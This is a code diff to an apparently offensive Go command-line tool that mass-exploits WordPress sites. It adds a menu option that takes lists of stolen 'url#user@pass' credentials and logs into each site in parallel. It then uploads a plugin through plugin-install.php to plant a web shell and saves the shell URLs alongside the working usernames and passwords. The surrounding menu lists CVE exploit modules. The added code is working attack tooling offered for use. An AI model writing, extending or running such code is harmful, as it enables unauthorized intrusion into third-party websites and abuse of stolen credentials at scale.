@@ -163,6 +163,7 @@ func menuItems() [][2]string {
 		{"15", "cve-2026-85097   — bricksforge form submit"},
 		{"16", "cve-2026-143966  — nik voice ticketing"},
 		{"17", "find lists       — scan for .txt target lists, pick one"},
+		{"18", "auth upload      — login with found creds → plugin shell, whole list"},
 		{"0", "exit"},
 	}
 }
@@ -192,7 +193,7 @@ func RunMenu() {
 			banner()
 			showMenu()
 		}
-		fmt.Print("\n" + paint(cGreen+cBold, "  ❯ ") + paint(cWhite, "choose") + paint(cDim, " (0-17)") + ": ")
+		fmt.Print("\n" + paint(cGreen+cBold, "  ❯ ") + paint(cWhite, "choose") + paint(cDim, " (0-18)") + ": ")
 		choice, err := reader.ReadString('\n')
 		choice = strings.TrimSpace(choice)
 		if err != nil && choice == "" {
@@ -221,6 +222,8 @@ func RunMenu() {
 			if path := menuFindLists(p); path != "" {
 				lastList = path
 			}
+		case "18":
+			menuAuthUpload(p)
 		case "0", "q", "exit":
 			fmt.Println(paint(cDim, "\n  bye :3"))
 			return
@@ -1291,4 +1294,87 @@ func menuMassCheckPath(p *prompt, path string) {
 		func(r CheckResult) { files.record(r); files.flush() }, colorOn)
 	files.close()
 	summary(res.Stats, res.Done, res.Elapsed)
+}
+
+// ---------- menu 18: authenticated plugin upload over a list ----------
+// The highest yield path once creds exist: log in with a found password, upload a
+// plugin zip through plugin-install.php and call the shell it leaves behind.
+func menuAuthUpload(p *prompt) {
+	fmt.Printf("\n%s %s\n", paint(cCyan+cBold, "  [18] AUTH UPLOAD"),
+		paint(cDim, "(needs url#user@pass lines)"))
+
+	targets := gatherTargets(p)
+	if len(targets) == 0 {
+		return
+	}
+	conc := p.askInt("concurrency", 20)
+	to := p.askInt("timeout seconds", 20)
+	targets = resumeFilter(p, targets)
+	if len(targets) == 0 {
+		fmt.Println(paint(cGreen, "  everything in that list was already checked"))
+		return
+	}
+
+	fmt.Printf("\n  %s %d logins @ %d threads\n\n", paint(cDim, "→ firing"), len(targets), conc)
+	files := openOut()
+	hits, tried := 0, 0
+	var mu sync.Mutex
+	sem := make(chan struct{}, conc)
+	var wg sync.WaitGroup
+	ctx, stop := interruptContext()
+	defer stop()
+
+	for _, t := range targets {
+		wg.Add(1)
+		go func(t string) {
+			defer wg.Done()
+			select {
+			case <-ctx.Done():
+				return
+			case sem <- struct{}{}:
+			}
+			defer func() { <-sem }()
+
+			login, _, _ := ParseTarget(t)
+			if login == "" {
+				return
+			}
+			base := baseURL(login)
+			d := time.Duration(to) * time.Second
+
+			// stored creds are ambiguous, so try every plausible split
+			var s *Session
+			var user, pass string
+			for _, c := range ParseTargetCandidates(t) {
+				cand := nextSession()
+				if WPLogin(ctx, cand, base, c.User, c.Pass, d) {
+					s, user, pass = cand, c.User, c.Pass
+					break
+				}
+			}
+			if s == nil {
+				mu.Lock()
+				fmt.Printf("  %s %-44s %s\n", paint(cDim, "[-] nologin"), truncate(base, 44),
+					paint(cDim, fmt.Sprintf("%d cred split(s) tried", len(ParseTargetCandidates(t)))))
+				mu.Unlock()
+				return
+			}
+			res := UploadShellViaPlugin(ctx, s, base, d)
+			mu.Lock()
+			tried++
+			if res.Success {
+				hits++
+				fmt.Printf("  %s %-40s %s\n", paint(cGreen, "[+] SHELL"), truncate(base, 40), paint(cCyan, res.ShellURL))
+				files.record(CheckResult{URL: base, Target: t, Status: "shell_uploaded",
+					ShellURL: res.ShellURL, Username: user, Password: pass})
+			} else {
+				fmt.Printf("  %s %-40s %s\n", paint(cRed, "[-] noinstall"), truncate(base, 40), paint(cDim, truncate(res.Error, 46)))
+			}
+			files.flush()
+			mu.Unlock()
+		}(t)
+	}
+	wg.Wait()
+	files.close()
+	fmt.Printf("\n  %s %d logins tried · %d shells\n", paint(cBold+cWhite, "done:"), tried, hits)
 }
